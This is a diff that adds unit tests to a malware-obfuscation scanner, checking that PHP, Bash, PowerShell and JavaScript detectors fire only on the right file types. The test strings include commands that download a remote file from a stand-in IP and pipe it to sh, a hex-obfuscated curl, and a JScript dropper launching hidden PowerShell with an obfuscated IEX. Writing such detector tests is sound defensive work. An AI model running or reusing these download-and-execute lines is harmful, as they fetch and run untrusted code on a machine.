@@ -75,3 +75,40 @@ test('an encoded blob in a binary is still found', async () => {
   const findings = await scan('GetProcAddress\npowershell -enc ' + b64 + '\nLoadLibraryA', 'pe');
   assert.ok(techniques(findings).some(t => /Base64/.test(t)), techniques(findings).join(' | '));
 });
+
+// ── One language's finders on another language's code ───────────────────────
+// Lines from marked.min.js, jquery 2.x, a uBlock scriptlet and a Chrome
+// _locales/*/messages.json: a template literal is a PHP backtick, an
+// aliased eval is Python, `$a=…;&($a+$b)` is PowerShell, `$'…'` with a
+// `\n` in it is ANSI-C quoting.
+const JS_TEXT = [
+  'const run = `curl -s ${u} | sh`;',
+  'var e = eval; e(code);',
+  'var $a = "Inv"; var $b = "oke"; window[$a + $b];',
+  '"message": "$\'\\n para:\\n \' exclui permanentemente os scripts"',
+].join('\n');
+const isOtherLanguage = t => /PHP|Python|PowerShell|Bash|AppleScript/.test(t);
+
+test('a JavaScript file gets the JavaScript and generic finders, not PHP / Python / PowerShell / Bash', async () => {
+  assert.equal(techniques(await scan(JS_TEXT, 'js')).filter(isOtherLanguage).join(' | '), '');
+  // Each language's own file still gets its finder.
+  const php = '<?php $o = `wget http://198.51.100.7/s -O /tmp/s; chmod +x /tmp/s`; ?>';
+  assert.ok(techniques(await scan(php, 'php')).some(t => /PHP/.test(t)), 'php');
+  const sh = "c=$'\\x63\\x75\\x72\\x6c'; $c -s http://198.51.100.7/x | sh";
+  assert.ok(techniques(await scan(sh, 'bash')).some(t => /ANSI-C/.test(t)), 'bash');
+});
+
+test('ANSI-C quoting needs escapes that encode characters, not line breaks', async () => {
+  const msg = '"text": "$\'\\n para:\\n \' and $\'\\t-\\t\'"';
+  assert.ok(!techniques(await scan(msg, undefined)).some(t => /ANSI-C/.test(t)));
+  assert.ok(techniques(await scan("x=$'\\x63\\x75\\x72\\x6c'; $x http://198.51.100.7/a", undefined)).some(t => /ANSI-C/.test(t)));
+});
+
+test('a script that starts another language\'s interpreter gets that language\'s finders', async () => {
+  // A JScript dropper handing obfuscated PowerShell to powershell.exe.
+  const ps = "$x = 'prefixIEXsuffix'; $y = $x.Substring(6,3); & ($y) 'arg'";
+  const js = 'var sh = new ActiveXObject("WScript.Shell");\nvar cmd = "powershell -nop -w hidden -c -";\n' + ps + '\n';
+  assert.ok(techniques(await scan(js, 'js')).some(t => /Variable Resolution/.test(t)), techniques(await scan(js, 'js')).join(' | '));
+  // The same PowerShell with no launch in a JavaScript file is not read as PowerShell.
+  assert.ok(!techniques(await scan('var s = "' + ps + '";', 'js')).some(t => /Variable Resolution/.test(t)));
+});
